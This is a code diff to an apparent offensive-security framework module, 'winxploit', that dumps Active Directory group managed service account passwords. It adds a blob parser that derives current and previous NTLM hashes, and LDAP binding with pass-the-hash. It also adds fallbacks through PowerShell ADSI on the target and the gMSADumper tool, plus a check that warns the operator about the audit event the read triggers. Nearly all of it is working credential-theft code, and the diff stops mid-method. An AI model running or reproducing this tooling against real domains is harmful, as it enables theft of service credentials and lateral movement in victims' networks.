@@ -41,8 +41,10 @@ MITRE ATT&CK:
 
 from __future__ import annotations
 
+import hashlib
 import json
 import logging
+import struct
 from datetime import UTC, datetime
 from typing import Any
 
@@ -58,6 +60,7 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 logger = logging.getLogger(__name__)
 
@@ -72,12 +75,139 @@ _LDAP_GMSA_FILTER_SPECIFIC = (
     "(sAMAccountName={account}))"
 )
 
-# MSDS-MANAGEDPASSWORD_BLOB structure offsets
-# https://docs.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e
-_BLOB_VERSION_OFFSET = 0
-_BLOB_RESERVED_OFFSET = 2
-_BLOB_LENGTH_OFFSET = 4
-_BLOB_CURRENT_PASSWORD_OFFSET = 8
+# MSDS-MANAGEDPASSWORD_BLOB structure layout
+# See: https://docs.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/
+#      a9019740-3d73-46ef-a9ae-3ea8eb86ac2e
+#
+# Offset  Size    Field
+# ------  ------  -----
+#  0      USHORT  Version (must be 1)
+#  2      USHORT  Reserved (must be 0)
+#  4      ULONG   Length (total blob length)
+#  8      USHORT  CurrentPasswordOffset
+# 10      USHORT  PreviousPasswordOffset (0 if no previous password)
+# 12      USHORT  QueryPasswordIntervalOffset
+# 14      USHORT  UnchangedPasswordIntervalOffset
+# Variable data follows the fixed header.
+_BLOB_HEADER_FORMAT = "<HHLHHHH"
+_BLOB_HEADER_SIZE = struct.calcsize(_BLOB_HEADER_FORMAT)  # 16 bytes
+_BLOB_EXPECTED_VERSION = 1
+
+
+# ---------------------------------------------------------------------------
+# MSDS-MANAGEDPASSWORD_BLOB parser
+# ---------------------------------------------------------------------------
+
+
+def _parse_managed_password_blob(
+    blob: bytes,
+) -> dict[str, Any]:
+    """Parse a raw MSDS-MANAGEDPASSWORD_BLOB and return extracted data.
+
+    Args:
+        blob: Raw binary blob from the ``msDS-ManagedPassword`` attribute.
+
+    Returns:
+        Dictionary with keys:
+        - ``current_password``: Raw UTF-16LE password bytes.
+        - ``previous_password``: Raw UTF-16LE previous password bytes or ``None``.
+        - ``nt_hash``: NTLM hash of the current password (hex string).
+        - ``previous_nt_hash``: NTLM hash of the previous password or ``""``.
+
+    Raises:
+        ValueError: If the blob is malformed or has an unexpected version.
+    """
+    if len(blob) < _BLOB_HEADER_SIZE:
+        raise ValueError(
+            f"Blob too short: {len(blob)} bytes (need at least {_BLOB_HEADER_SIZE})"
+        )
+
+    (
+        version,
+        reserved,
+        length,
+        current_pw_offset,
+        previous_pw_offset,
+        query_interval_offset,
+        unchanged_interval_offset,
+    ) = struct.unpack_from(_BLOB_HEADER_FORMAT, blob, 0)
+
+    if version != _BLOB_EXPECTED_VERSION:
+        raise ValueError(
+            f"Unexpected blob version: {version} (expected {_BLOB_EXPECTED_VERSION})"
+        )
+
+    if length > len(blob):
+        raise ValueError(
+            f"Blob declares length {length} but only {len(blob)} bytes available"
+        )
+
+    # --- Extract current password ---
+    if current_pw_offset == 0 or current_pw_offset >= length:
+        raise ValueError(
+            f"Invalid CurrentPasswordOffset: {current_pw_offset}"
+        )
+
+    # Determine end of current password region.
+    # The password extends until the next field or end of blob.
+    # Possible delimiters: PreviousPasswordOffset, QueryPasswordIntervalOffset,
+    # UnchangedPasswordIntervalOffset, or Length.
+    boundaries = [length]
+    for offset in (
+        previous_pw_offset,
+        query_interval_offset,
+        unchanged_interval_offset,
+    ):
+        if offset > current_pw_offset:
+            boundaries.append(offset)
+    current_pw_end = min(boundaries)
+
+    current_password = blob[current_pw_offset:current_pw_end]
+
+    # Strip trailing null bytes (UTF-16LE null terminator = 0x00 0x00).
+    # The password itself IS the raw bytes; we only strip the final null
+    # terminator pair if present.
+    if len(current_password) >= 2 and current_password[-2:] == b"\x00\x00":
+        current_password = current_password[:-2]
+
+    # --- Compute NTLM hash for current password ---
+    # NTLM hash = MD4(raw_password_bytes).
+    # The password IS already the UTF-16LE encoded bytes.  We hash them
+    # directly -- do NOT re-encode.
+    nt_hash = hashlib.new("md4", current_password).hexdigest()
+
+    # --- Extract previous password (if present) ---
+    previous_password: bytes | None = None
+    previous_nt_hash = ""
+    if previous_pw_offset > 0 and previous_pw_offset < length:
+        # Previous password ends at the next field after it.
+        prev_boundaries = [length]
+        for offset in (query_interval_offset, unchanged_interval_offset):
+            if offset > previous_pw_offset:
+                prev_boundaries.append(offset)
+        previous_pw_end = min(prev_boundaries)
+        previous_password = blob[previous_pw_offset:previous_pw_end]
+        if (
+            len(previous_password) >= 2
+            and previous_password[-2:] == b"\x00\x00"
+        ):
+            previous_password = previous_password[:-2]
+        if previous_password:
+            previous_nt_hash = hashlib.new(
+                "md4", previous_password
+            ).hexdigest()
+
+    return {
+        "current_password": current_password,
+        "previous_password": previous_password,
+        "nt_hash": nt_hash,
+        "previous_nt_hash": previous_nt_hash,
+    }
+
+
+# ---------------------------------------------------------------------------
+# Module
+# ---------------------------------------------------------------------------
 
 
 class gMSAModule(BaseModule):
@@ -86,6 +216,13 @@ class gMSAModule(BaseModule):
 
     This module performs a read-only LDAP query to retrieve the
     ``msDS-ManagedPassword`` attribute and parse the password blob.
+
+    **Retrieval strategy** (ordered by preference):
+
+    1. **Native LDAP** (``ldap3`` on the attacker machine) -- direct,
+       no dependency on target-side tooling.
+    2. **PowerShell ADSI** -- fallback via session if ldap3 is unavailable.
+    3. **gMSADumper** external tool -- last resort, args are sanitised.
 
     Typical usage::
 
@@ -173,6 +310,13 @@ class gMSAModule(BaseModule):
             required=True,
             default=389,
         )
+        self.register_option(
+            name="USE_SSL",
+            description="Use LDAPS (port 636) instead of plain LDAP",
+            option_type=OptionType.BOOLEAN,
+            required=False,
+            default=False,
+        )
 
     # ======================================================================
     # Lifecycle
@@ -222,7 +366,13 @@ class gMSAModule(BaseModule):
         )
 
     async def run(self, session: Any) -> ModuleResult:
-        """Retrieve gMSA passwords via LDAP."""
+        """Retrieve gMSA passwords via LDAP.
+
+        Strategy (in order):
+            1. Native LDAP via ``ldap3`` on the attacker machine.
+            2. PowerShell ADSI query on the target (via session).
+            3. External ``gMSADumper`` tool (sanitised arguments).
+        """
         start_time = datetime.now(UTC)
         output_lines: list[str] = []
         credentials: list[CredentialInfo] = []
@@ -234,6 +384,7 @@ class gMSAModule(BaseModule):
         ntlm_hash = self.get_option("NTLM_HASH")
         target_account = self.get_option("TARGET_ACCOUNT")
         ldap_port = self.get_option("LDAP_PORT")
+        use_ssl = self.get_option("USE_SSL")
 
         output_lines.append("=" * 72)
         output_lines.append("  gMSA Password Retrieval")
@@ -256,7 +407,7 @@ class gMSAModule(BaseModule):
             # ------------------------------------------------------------------
             # Step 1: Enumerate gMSA accounts
             # ------------------------------------------------------------------
-            output_lines.append("[*] Step 1: Enumerating gMSA accounts via LDAP ...")
+            output_lines.append("[*] Step 1: Enumerating gMSA accounts ...")
 
             gmsa_accounts = await self._enumerate_gmsa(
                 session, rhost, ldap_port, domain, username, password,
@@ -287,15 +438,17 @@ class gMSAModule(BaseModule):
                 sam = acct.get("samAccountName", "Unknown")
                 output_lines.append(f"[*] Processing: {sam}")
 
-                # Try gMSADumper
                 gmsa_result = await self._read_gmsa_password(
                     session, rhost, ldap_port, domain, username, password,
-                    ntlm_hash, sam,
+                    ntlm_hash, sam, use_ssl=use_ssl,
                 )
 
                 if gmsa_result:
                     nt_hash = gmsa_result.get("nt_hash", "")
                     output_lines.append(f"[+]   NTLM Hash: {nt_hash}")
+                    output_lines.append(
+                        f"[+]   Method: {gmsa_result.get('method', 'unknown')}"
+                    )
 
                     if gmsa_result.get("previous_nt_hash"):
                         output_lines.append(
@@ -306,6 +459,7 @@ class gMSAModule(BaseModule):
                         "account": sam,
                         "nt_hash": nt_hash,
                         "previous_nt_hash": gmsa_result.get("previous_nt_hash", ""),
+                        "method": gmsa_result.get("method", "unknown"),
                     })
 
                     credentials.append(CredentialInfo(
@@ -354,6 +508,7 @@ class gMSAModule(BaseModule):
             output_lines.append("=" * 72)
 
         except Exception as exc:
+            logger.exception("gMSA module failed")
             return ModuleResult.failure(
                 error=f"gMSA password retrieval failed: {exc}",
                 output="\n".join(output_lines),
@@ -379,6 +534,27 @@ class gMSAModule(BaseModule):
             end_time=end_time,
         )
 
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check defense posture before execution."""
+        warnings: list[str] = []
+
+        # Warn about audit trail
+        warnings.append(
+            "Reading msDS-ManagedPassword generates Event ID 4662 "
+            "(DS Access) if object access auditing is enabled on the DC."
+        )
+
+        # Verify credentials are provided
+        password = self.get_option("PASSWORD")
+        ntlm_hash = self.get_option("NTLM_HASH")
+        if not password and not ntlm_hash:
+            warnings.append(
+                "No credentials configured -- either PASSWORD or NTLM_HASH "
+                "is required for LDAP authentication."
+            )
+
+        return warnings
+
     # ======================================================================
     # Internal helpers -- network / exec
     # ======================================================================
@@ -395,20 +571,539 @@ class gMSAModule(BaseModule):
         return (str(result) if result else "", "", 0)
 
     async def _check_port(self, session: Any, host: str, port: int) -> bool:
-        """Return ``True`` if *host*:*port* is reachable."""
+        """Return ``True`` if *host*:*port* is reachable.
+
+        Uses sanitised arguments for the port-check command.
+        """
         try:
+            safe_host = sanitize_command_arg(str(host))
+            safe_port = sanitize_command_arg(str(port))
             stdout, _, rc = await self._exec(
                 session,
-                f"powershell -NoProfile -Command "
-                f"\"(Test-NetConnection -ComputerName {host} -Port {port} "
-                f"-WarningAction SilentlyContinue).TcpTestSucceeded\"",
+                f'powershell -NoProfile -Command "'
+                f"(Test-NetConnection -ComputerName '{safe_host}' "
+                f"-Port {safe_port} "
+                f'-WarningAction SilentlyContinue).TcpTestSucceeded"',
             )
             return rc == 0 and stdout.strip().lower() == "true"
         except Exception:
             return False
 
     # ======================================================================
-    # Internal helpers -- gMSA operations
+    # Native LDAP via ldap3 (attacker-side)
+    # ======================================================================
+
+    def _get_ldap3(self) -> Any | None:
+        """Try to import ldap3; return the module or ``None``."""
+        try:
+            import ldap3  # noqa: F811
+            return ldap3
+        except ImportError:
+            logger.debug("ldap3 not available on attacker machine")
+            return None
+
+    def _build_ldap_connection(
+        self,
+        ldap3_mod: Any,
+        rhost: str,
+        ldap_port: int,
+        domain: str,
+        username: str,
+        password: str | None,
+        ntlm_hash: str | None,
+        use_ssl: bool = False,
+    ) -> Any:
+        """Create and bind an ldap3 Connection object.
+
+        Args:
+            ldap3_mod: The imported ``ldap3`` module.
+            rhost: DC hostname or IP.
+            ldap_port: LDAP port number.
+            domain: AD domain name.
+            username: Domain username.
+            password: Cleartext password (or ``None``).
+            ntlm_hash: NTLM hash for pass-the-hash (or ``None``).
+            use_ssl: Whether to use LDAPS.
+
+        Returns:
+            A bound ``ldap3.Connection`` object.
+
+        Raises:
+            Exception: If connection or bind fails.
+        """
+        server = ldap3_mod.Server(
+            rhost,
+            port=ldap_port,
+            use_ssl=use_ssl,
+            get_info=ldap3_mod.ALL,
+        )
+
+        user_dn = f"{domain}\\{username}"
+
+        if ntlm_hash and not password:
+            # Pass-the-hash via NTLM authentication
+            normalized = self._normalize_ntlm_hash(ntlm_hash)
+            lm_hash, nt_hash = normalized.split(":")
+            conn = ldap3_mod.Connection(
+                server,
+                user=user_dn,
+                password=lm_hash + ":" + nt_hash,
+                authentication=ldap3_mod.NTLM,
+                auto_bind=True,
+            )
+        else:
+            conn = ldap3_mod.Connection(
+                server,
+                user=user_dn,
+                password=password or "",
+                authentication=ldap3_mod.NTLM,
+                auto_bind=True,
+            )
+
+        return conn
+
+    def _native_ldap_enumerate(
+        self,
+        rhost: str,
+        ldap_port: int,
+        domain: str,
+        username: str,
+        password: str | None,
+        ntlm_hash: str | None,
+        target_account: str | None = None,
+        use_ssl: bool = False,
+    ) -> list[dict[str, Any]]:
+        """Enumerate gMSA accounts using native ldap3 (attacker-side).
+
+        Returns:
+            List of account dicts or empty list on failure.
+        """
+        ldap3_mod = self._get_ldap3()
+        if ldap3_mod is None:
+            return []
+
+        base_dn = self._domain_to_base_dn(domain)
+
+        if target_account:
+            acct_name = target_account.rstrip("$") + "$"
+            ldap_filter = _LDAP_GMSA_FILTER_SPECIFIC.format(account=acct_name)
+        else:
+            ldap_filter = _LDAP_GMSA_FILTER
+
+        conn = None
+        try:
+            conn = self._build_ldap_connection(
+                ldap3_mod, rhost, ldap_port, domain, username,
+                password, ntlm_hash, use_ssl,
+            )
+
+            conn.search(
+                base_dn,
+                ldap_filter,
+                attributes=[
+                    "sAMAccountName",
+                    "description",
+                    "msDS-GroupMSAMembership",
+                    "msDS-ManagedPasswordInterval",
+                ],
+            )
+
+            accounts: list[dict[str, Any]] = []
+            for entry in conn.entries:
+                sam = str(entry.sAMAccountName) if hasattr(entry, "sAMAccountName") else "?"
+                desc = ""
+                if hasattr(entry, "description"):
+                    try:
+                        desc = str(entry.description)
+                    except Exception:
+                        desc = ""
+                accounts.append({
+                    "samAccountName": sam,
+                    "description": desc,
+                })
+
+            logger.info("Native LDAP enumeration found %d gMSA account(s)", len(accounts))
+            return accounts
+
+        except Exception as exc:
+            logger.debug("Native LDAP enumeration failed: %s", exc)
+            return []
+        finally:
+            if conn is not None:
+                try:
+                    conn.unbind()
+                except Exception:
+                    pass
+
+    def _native_ldap_read_password(
+        self,
+        rhost: str,
+        ldap_port: int,
+        domain: str,
+        username: str,
+        password: str | None,
+        ntlm_hash: str | None,
+        target_sam: str,
+        use_ssl: bool = False,
+    ) -> dict[str, str] | None:
+        """Read and parse msDS-ManagedPassword via native ldap3 (attacker-side).
+
+        Returns:
+            Dict with ``nt_hash``, ``previous_nt_hash``, ``method`` keys,
+            or ``None`` on failure.
+        """
+        ldap3_mod = self._get_ldap3()
+        if ldap3_mod is None:
+            return None
+
+        base_dn = self._domain_to_base_dn(domain)
+        acct_name = target_sam.rstrip("$") + "$"
+        ldap_filter = _LDAP_GMSA_FILTER_SPECIFIC.format(account=acct_name)
+
+        conn = None
+        try:
+            conn = self._build_ldap_connection(
+                ldap3_mod, rhost, ldap_port, domain, username,
+                password, ntlm_hash, use_ssl,
+            )
+
+            conn.search(
+                base_dn,
+                ldap_filter,
+                attributes=["msDS-ManagedPassword"],
+            )
+
+            if not conn.entries:
+                logger.debug("No LDAP entries returned for %s", target_sam)
+                return None
+
+            entry = conn.entries[0]
+
+            # Access raw binary value of msDS-ManagedPassword
+            if not hasattr(entry, "msDS-ManagedPassword"):
+                logger.debug("Entry for %s has no msDS-ManagedPassword attribute", target_sam)
+                return None
+
+            raw_attr = entry["msDS-ManagedPassword"]
+            if not raw_attr.raw_values:
+                logger.debug("msDS-ManagedPassword is empty for %s", target_sam)
+                return None
+
+            blob = raw_attr.raw_values[0]
+
+            # Parse the MSDS-MANAGEDPASSWORD_BLOB structure
+            parsed = _parse_managed_password_blob(blob)
+
+            return {
+                "nt_hash": parsed["nt_hash"],
+                "previous_nt_hash": parsed.get("previous_nt_hash", ""),
+                "method": "native_ldap",
+            }
+
+        except ValueError as exc:
+            logger.warning("Blob parsing failed for %s: %s", target_sam, exc)
+            return None
+        except Exception as exc:
+            logger.debug("Native LDAP password read failed for %s: %s", target_sam, exc)
+            return None
+        finally:
+            if conn is not None:
+                try:
+                    conn.unbind()
+                except Exception:
+                    pass
+
+    # ======================================================================
+    # Fallback: PowerShell ADSI query (via session on target)
+    # ======================================================================
+
+    async def _powershell_adsi_enumerate(
+        self,
+        session: Any,
+        domain: str,
+        target_account: str | None = None,
+    ) -> list[dict[str, Any]]:
+        """Enumerate gMSA accounts via PowerShell ADSI on the target.
+
+        This fallback runs a PowerShell command on the target via the
+        session.  All user-supplied values are sanitised.
+
+        Returns:
+            List of account dicts or empty list on failure.
+        """
+        try:
+            safe_domain = sanitize_command_arg(domain)
+        except ValueError as exc:
+            logger.warning("Domain name failed sanitisation: %s", exc)
+            return []
+
+        base_dn = self._domain_to_base_dn(safe_domain)
+
+        if target_account:
+            try:
+                safe_account = sanitize_command_arg(
+                    target_account.rstrip("$") + "$"
+                )
+            except ValueError as exc:
+                logger.warning("Target account failed sanitisation: %s", exc)
+                return []
+            filter_str = (
+                f"(&(objectClass=msDS-GroupManagedServiceAccount)"
+                f"(sAMAccountName={safe_account}))"
+            )
+        else:
+            filter_str = "(objectClass=msDS-GroupManagedServiceAccount)"
+
+        # Build a PowerShell ADSI searcher command.  All interpolated
+        # values have been sanitised above.
+        ps_script = (
+            f"$searcher = New-Object DirectoryServices.DirectorySearcher; "
+            f"$searcher.SearchRoot = [ADSI]'LDAP://{sanitize_command_arg(base_dn)}'; "
+            f"$searcher.Filter = '{sanitize_command_arg(filter_str)}'; "
+            f"$searcher.PropertiesToLoad.AddRange(@('samaccountname','description')); "
+            f"$results = $searcher.FindAll(); "
+            f"$out = @(); "
+            f"foreach ($r in $results) {{ "
+            f"  $out += @{{ "
+            f"    samAccountName = $r.Properties['samaccountname'][0]; "
+            f"    description = if ($r.Properties['description']) {{ $r.Properties['description'][0] }} else {{ '' }} "
+            f"  }} "
+            f"}}; "
+            f"$out | ConvertTo-Json -Compress"
+        )
+
+        try:
+            stdout, stderr, rc = await self._exec(
+                session,
+                f'powershell -NoProfile -Command "{sanitize_command_arg(ps_script)}"',
+            )
+            if rc != 0 or not stdout.strip():
+                logger.debug(
+                    "PowerShell ADSI enumeration failed (rc=%d): %s",
+                    rc, stderr,
+                )
+                return []
+
+            try:
+                data = json.loads(stdout.strip())
+            except (json.JSONDecodeError, ValueError) as exc:
+                logger.debug("Failed to parse PowerShell JSON output: %s", exc)
+                return []
+
+            # Normalise: single object vs array
+            if isinstance(data, dict):
+                data = [data]
+            if not isinstance(data, list):
+                return []
+
+            return [
+                {
+                    "samAccountName": item.get("samAccountName", "?"),
+                    "description": item.get("description", ""),
+                }
+                for item in data
+                if isinstance(item, dict)
+            ]
+
+        except Exception as exc:
+            logger.debug("PowerShell ADSI enumeration exception: %s", exc)
+            return []
+
+    async def _powershell_adsi_read_password(
+        self,
+        session: Any,
+        domain: str,
+        target_sam: str,
+    ) -> dict[str, str] | None:
+        """Read msDS-ManagedPassword via PowerShell ADSI on the target.
+
+        Uses ADSI to read the raw binary blob and outputs hex-encoded
+        bytes which are then parsed locally on the attacker side.
+
+        Returns:
+            Dict with ``nt_hash``, ``previous_nt_hash``, ``method`` or ``None``.
+        """
+        try:
+            safe_domain = sanitize_command_arg(domain)
+            safe_sam = sanitize_command_arg(target_sam.rstrip("$") + "$")
+        except ValueError as exc:
+            logger.warning("Argument sanitisation failed: %s", exc)
+            return None
+
+        base_dn = self._domain_to_base_dn(safe_domain)
+
+        # Read the raw blob via ADSI and output as hex string
+        ps_script = (
+            f"$searcher = New-Object DirectoryServices.DirectorySearcher; "
+            f"$searcher.SearchRoot = [ADSI]'LDAP://{sanitize_command_arg(base_dn)}'; "
+            f"$searcher.Filter = '(&(objectClass=msDS-GroupManagedServiceAccount)"
+            f"(sAMAccountName={safe_sam}))'; "
+            f"$searcher.PropertiesToLoad.Add('msDS-ManagedPassword') | Out-Null; "
+            f"$result = $searcher.FindOne(); "
+            f"if ($result -and $result.Properties['msds-managedpassword']) {{ "
+            f"  $blob = [byte[]]$result.Properties['msds-managedpassword'][0]; "
+            f"  [System.BitConverter]::ToString($blob).Replace('-','') "
+            f"}} else {{ "
+            f"  Write-Output 'NOT_FOUND' "
+            f"}}"
+        )
+
+        try:
+            stdout, stderr, rc = await self._exec(
+                session,
+                f'powershell -NoProfile -Command "{sanitize_command_arg(ps_script)}"',
+            )
+            if rc != 0 or not stdout.strip():
+                logger.debug(
+                    "PowerShell ADSI password read failed (rc=%d): %s",
+                    rc, stderr,
+                )
+                return None
+
+            output = stdout.strip()
+            if output == "NOT_FOUND":
+                logger.debug("msDS-ManagedPassword not found via ADSI for %s", target_sam)
+                return None
+
+            # Convert hex string back to bytes and parse the blob
+            try:
+                blob = bytes.fromhex(output)
+            except ValueError as exc:
+                logger.debug("Failed to decode hex blob from ADSI: %s", exc)
+                return None
+
+            try:
+                parsed = _parse_managed_password_blob(blob)
+            except ValueError as exc:
+                logger.warning("Blob parsing failed for %s: %s", target_sam, exc)
+                return None
+
+            return {
+                "nt_hash": parsed["nt_hash"],
+                "previous_nt_hash": parsed.get("previous_nt_hash", ""),
+                "method": "powershell_adsi",
+            }
+
+        except Exception as exc:
+            logger.debug("PowerShell ADSI password read exception: %s", exc)
+            return None
+
+    # ======================================================================
+    # Fallback: gMSADumper external tool (sanitised)
+    # ======================================================================
+
+    async def _gmsadumper_enumerate(
+        self,
+        session: Any,
+        rhost: str,
+        domain: str,
+        username: str,
+        password: str | None,
+        ntlm_hash: str | None,
+    ) -> list[dict[str, Any]]:
+        """Enumerate gMSA accounts via the external gMSADumper tool.
+
+        All arguments are sanitised before being passed to the command.
+
+        Returns:
+            List of account dicts or empty list on failure.
+        """
+        try:
+            cmd = self._build_gmsadumper_command(
+                rhost, domain, username, password, ntlm_hash,
+            )
+        except ValueError as exc:
+            logger.warning("gMSADumper command build failed: %s", exc)
+            return []
+
+        try:
+            stdout, stderr, rc = await self._exec(session, cmd)
+            if rc == 0 and stdout.strip():
+                return self._parse_gmsa_dumper_output(stdout)
+        except Exception as exc:
+            logger.debug("gMSADumper enumeration failed: %s", exc)
+
+        return []
+
+    async def _gmsadumper_read_password(
+        self,
+        session: Any,
+        rhost: str,
+        domain: str,
+        username: str,
+        password: str | None,
+        ntlm_hash: str | None,
+        target_sam: str,
+    ) -> dict[str, str] | None:
+        """Read gMSA password via the external gMSADumper tool.
+
+        All arguments are sanitised before being passed to the command.
+
+        Returns:
+            Dict with ``nt_hash``, ``previous_nt_hash``, ``method`` or ``None``.
+        """
+        try:
+            cmd = self._build_gmsadumper_command(
+                rhost, domain, username, password, ntlm_hash,
+            )
+        except ValueError as exc:
+            logger.warning("gMSADumper command build failed: %s", exc)
+            return None
+
+        try:
+            stdout, stderr, rc = await self._exec(session, cmd)
+            if rc == 0:
+                parsed = self._parse_gmsa_hash(stdout, target_sam)
+                if parsed:
+                    parsed["method"] = "gmsadumper"
+                    return parsed
+        except Exception as exc:
+            logger.debug("gMSADumper password read failed: %s", exc)
+
+        return None
+
+    def _build_gmsadumper_command(
+        self,
+        rhost: str,
+        domain: str,
+        username: str,
+        password: str | None,
+        ntlm_hash: str | None,
+    ) -> str:
+        """Build a sanitised gMSADumper command string.
+
+        All user-provided values are passed through
+        :func:`sanitize_command_arg` to prevent command injection.
+
+        Returns:
+            The safe command string.
+
+        Raises:
+            ValueError: If any argument fails sanitisation.
+        """
+        safe_domain = sanitize_command_arg(domain)
+        safe_rhost = sanitize_command_arg(str(rhost))
+        safe_username = sanitize_command_arg(username)
+
+        parts = [
+            "gMSADumper.py",
+            "-d", safe_domain,
+            "-l", safe_rhost,
+            "-u", safe_username,
+        ]
+        if password:
+            safe_password = sanitize_command_arg(password)
+            parts.extend(["-p", safe_password])
+        if ntlm_hash:
+            safe_hash = sanitize_command_arg(
+                self._normalize_ntlm_hash(ntlm_hash)
+            )
+            parts.extend(["-hashes", safe_hash])
+
+        return " ".join(parts)
+
+    # ======================================================================
+    # Orchestration helpers
     # ======================================================================
 
     async def _enumerate_gmsa(
@@ -422,57 +1117,41 @@ class gMSAModule(BaseModule):
         ntlm_hash: str | None,
         target_account: str | None = None,
     ) -> list[dict[str, Any]]:
-        """Enumerate gMSA accounts via LDAP."""
-        base_dn = self._domain_to_base_dn(domain)
+        """Enumerate gMSA accounts using the three-tier strategy.
 
-        if target_account:
-            # Remove trailing $ if present for filter
-            acct_name = target_account.rstrip("$") + "$"
-            ldap_filter = _LDAP_GMSA_FILTER_SPECIFIC.format(account=acct_name)
-        else:
-            ldap_filter = _LDAP_GMSA_FILTER
+        1. Native LDAP (ldap3 on attacker).
+        2. PowerShell ADSI (on target via session).
+        3. gMSADumper external tool.
+        """
+        use_ssl = self.get_option("USE_SSL")
 
-        # Try gMSADumper tool first
-        cmd_parts = ["gMSADumper.py", "-d", domain, "-l", rhost, "-u", username]
-        if password:
-            cmd_parts.extend(["-p", password])
-        if ntlm_hash:
-            cmd_parts.extend(["-hashes", self._normalize_ntlm_hash(ntlm_hash)])
-
-        cmd = " ".join(cmd_parts)
-        try:
-            stdout, stderr, rc = await self._exec(session, cmd)
-            if rc == 0 and stdout.strip():
-                return self._parse_gmsa_dumper_output(stdout)
-        except Exception:
-            pass
-
-        # Fallback: direct LDAP query
-        script = (
-            f"python3 -c \"\n"
-            f"import ldap3, json\n"
-            f"s = ldap3.Server('{rhost}', port={ldap_port}, get_info=ldap3.ALL)\n"
-            f"c = ldap3.Connection(s, user='{domain}\\\\{username}', "
-            f"password='{password or ''}', auto_bind=True)\n"
-            f"c.search('{base_dn}', '{ldap_filter}', "
-            f"attributes=['sAMAccountName','description','msDS-GroupMSAMembership',"
-            f"'msDS-ManagedPasswordInterval'])\n"
-            f"results = []\n"
-            f"for entry in c.entries:\n"
-            f"    results.append({{\n"
-            f"        'samAccountName': str(entry.sAMAccountName),\n"
-            f"        'description': str(entry.description) if hasattr(entry, 'description') else '',\n"
-            f"    }})\n"
-            f"print(json.dumps(results))\n"
-            f"c.unbind()\n"
-            f"\""
+        # --- Strategy 1: Native LDAP (attacker-side) ---
+        logger.debug("Trying native LDAP enumeration ...")
+        accounts = self._native_ldap_enumerate(
+            rhost, ldap_port, domain, username, password,
+            ntlm_hash, target_account, use_ssl=use_ssl,
         )
-        try:
-            stdout, _, rc = await self._exec(session, script)
-            if rc == 0 and stdout.strip():
-                return json.loads(stdout.strip())
-        except Exception:
-            pass
+        if accounts:
+            logger.info("gMSA enumeration succeeded via native LDAP")
+            return accounts
+
+        # --- Strategy 2: PowerShell ADSI (target-side) ---
+        logger.debug("Trying PowerShell ADSI enumeration ...")
+        accounts = await self._powershell_adsi_enumerate(
+            session, domain, target_account,
+        )
+        if accounts:
+            logger.info("gMSA enumeration succeeded via PowerShell ADSI")
+            return accounts
+
+        # --- Strategy 3: gMSADumper external tool ---
+        logger.debug("Trying gMSADumper enumeration ...")
+        accounts = await self._gmsadumper_enumerate(
+            session, rhost, domain, username, password, ntlm_hash,
+        )
+        if accounts:
+            logger.info("gMSA enumeration succeeded via gMSADumper")
+            return accounts
 
         return []
 
@@ -486,65 +1165,57 @@ class gMSAModule(BaseModule):
         password: str | None,
         ntlm_hash: str | None,
         target_sam: str,
+        use_ssl: bool = False,
     ) -> dict[str, str] | None:
-        """Read and parse the msDS-ManagedPassword attribute for a gMSA."""
-        # Try gMSADumper
-        cmd_parts = ["gMSADumper.py", "-d", domain, "-l", rhost, "-u", username]
-        if password:
-            cmd_parts.extend(["-p", password])
-        if ntlm_hash:
-            cmd_parts.extend(["-hashes", self._normalize_ntlm_hash(ntlm_hash)])
+        """Read and parse msDS-ManagedPassword using the three-tier strategy.
 
-        cmd = " ".join(cmd_parts)
-        try:
-            stdout, stderr, rc = await self._exec(session, cmd)
-            if rc == 0:
-                parsed = self._parse_gmsa_hash(stdout, target_sam)
-                if parsed:
-                    return parsed
-        except Exception:
-            pass
-
-        # Fallback: direct LDAP read of msDS-ManagedPassword
-        base_dn = self._domain_to_base_dn(domain)
-        script = (
-            f"python3 -c \"\n"
-            f"import ldap3, hashlib, binascii, struct, json\n"
-            f"s = ldap3.Server('{rhost}', port={ldap_port}, get_info=ldap3.ALL)\n"
-            f"c = ldap3.Connection(s, user='{domain}\\\\{username}', "
-            f"password='{password or ''}', auto_bind=True)\n"
-            f"c.search('{base_dn}', "
-            f"'(&(objectClass=msDS-GroupManagedServiceAccount)(sAMAccountName={target_sam}))', "
-            f"attributes=['msDS-ManagedPassword'])\n"
-            f"if c.entries and hasattr(c.entries[0], 'msDS-ManagedPassword'):\n"
-            f"    blob = c.entries[0]['msDS-ManagedPassword'].raw_values[0]\n"
-            f"    # MSDS-MANAGEDPASSWORD_BLOB: skip 16 bytes header, next is current password offset\n"
-            f"    if len(blob) > 24:\n"
-            f"        # Version (2), Reserved (2), Length (4), CurrentPasswordOffset (2)\n"
-            f"        curr_offset = struct.unpack_from('<H', blob, 8)[0]\n"
-            f"        # Password is UTF-16LE null-terminated starting at curr_offset\n"
-            f"        pw_start = curr_offset\n"
-            f"        pw_data = blob[pw_start:pw_start+256]\n"
-            f"        # Compute NTLM hash: MD4(UTF-16LE(password))\n"
-            f"        nt_hash = hashlib.new('md4', pw_data).hexdigest()\n"
-            f"        print(json.dumps({{'nt_hash': nt_hash}}))\n"
-            f"    else:\n"
-            f"        print(json.dumps({{'error': 'blob too short'}}))\n"
-            f"else:\n"
-            f"    print(json.dumps({{'error': 'not found'}}))\n"
-            f"c.unbind()\n"
-            f"\""
+        1. Native LDAP (ldap3 on attacker).
+        2. PowerShell ADSI (on target via session).
+        3. gMSADumper external tool.
+        """
+        # --- Strategy 1: Native LDAP (attacker-side) ---
+        logger.debug("Trying native LDAP password read for %s ...", target_sam)
+        result = self._native_ldap_read_password(
+            rhost, ldap_port, domain, username, password,
+            ntlm_hash, target_sam, use_ssl=use_ssl,
         )
-        try:
-            stdout, _, rc = await self._exec(session, script)
-            if rc == 0 and stdout.strip():
-                result = json.loads(stdout.strip())
-                if "nt_hash" in result:
-                    return result
-        except Exception:
-            pass
+        if result:
+            logger.info(
+                "gMSA password read succeeded via native LDAP for %s",
+                target_sam,
+            )
+            return result
+
+        # --- Strategy 2: PowerShell ADSI (target-side) ---
+        logger.debug("Trying PowerShell ADSI password read for %s ...", target_sam)
+        result = await self._powershell_adsi_read_password(
+            session, domain, target_sam,
+        )
+        if result:
+            logger.info(
+                "gMSA password read succeeded via PowerShell ADSI for %s",
+                target_sam,
+            )
+            return result
+
+        # --- Strategy 3: gMSADumper external tool ---
